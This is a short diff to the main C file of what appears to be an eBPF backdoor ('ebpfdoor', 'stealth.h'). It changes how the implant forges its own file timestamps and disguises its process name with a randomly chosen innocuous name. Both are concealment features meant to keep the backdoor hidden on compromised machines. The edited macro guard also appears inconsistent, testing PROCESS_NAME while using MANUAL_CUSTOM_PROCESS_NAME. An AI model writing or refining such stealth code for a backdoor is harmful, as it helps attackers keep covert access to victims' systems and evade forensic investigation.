@@ -1,6 +1,6 @@
 #include "ebpfdoor.h"
 #include "stealth.h"
-#include "packet.h"
+#include "handle.h"
 
 #include <stdio.h>
 #include <stdlib.h>
@@ -62,13 +62,9 @@ int main(int argc, char *argv[]) {
 
     srand(time(NULL));
 
-#ifdef MANUAL_CUSTOM_TIME
-    set_custom_time(argv[0], MANUAL_CUSTOM_TIME, MANUAL_CUSTOM_TIME);
-#else
-    set_custom_time(argv[0], 1225394236, 1225394236);
-#endif
+    set_custom_time(argv[0], FILE_AM_TIME, FILE_AM_TIME);
 
-#ifdef MANUAL_CUSTOM_PROCESS_NAME
+#ifdef PROCESS_NAME
     set_process_name(argc, argv, MANUAL_CUSTOM_PROCESS_NAME);
 #else
     set_process_name(argc, argv, self[rand()%sizeof(self)/sizeof(self[0])]);
